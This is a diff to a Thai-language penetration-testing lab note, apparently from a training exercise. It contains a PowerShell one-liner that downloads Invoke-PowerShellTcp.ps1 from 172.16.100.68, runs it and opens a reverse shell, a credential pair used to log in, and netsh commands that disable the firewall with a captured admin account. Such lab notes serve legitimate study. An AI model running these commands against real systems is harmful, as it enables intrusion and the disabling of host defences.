@@ -33,7 +33,7 @@ Try to login builduser:builduser and It's work
 
 สั่งให้รันคำสั่งไปโหลดไฟล์แล้วรัน  (revshell)
 ```powershell
-powershell.exe iex (iwr http://172.16.100.68/Invoke-PowerShellTcp.ps1 -UseBasicParsing);Power -Reverse -IPAddress 172.16.100.68 -Port 8888
+powershell.exe iex (iwr http://172.16.100.68/Invoke-PowerShellTcp.ps1 -UseBasicParsing);Power -Reverse -IPAddress 172.16.100.68 -Port 443
 ```
 ![[Pasted image 20260823174022.png]]
 
@@ -49,11 +49,15 @@ powershell.exe iex (iwr http://172.16.100.68/Invoke-PowerShellTcp.ps1 -UseBasicP
 ```
 ![[Pasted image 20260823174302.png]]
 
+ปิด Firewall ด้วย Local Admin ที่ได้มา (่john)
+```powershell
+netsh advfirewall set allprofiles state off #สั่งปืด
+
+netsh advfirewall show allprofiles state #ดูว่าปิดจริงมั้ย
+```
+![[Pasted image 20260823180020.png]]
+
 สั่ง Build แล้วเข้าไปดู output
 ![[Pasted image 20260823174446.png]]
 
-ปิด Firewall ด้วย Local Admin ที่ได้มา (่john)
-```
-netsh advfirewall show allprofiles state
-```
-![[Pasted image 20260823180020.png]]
+
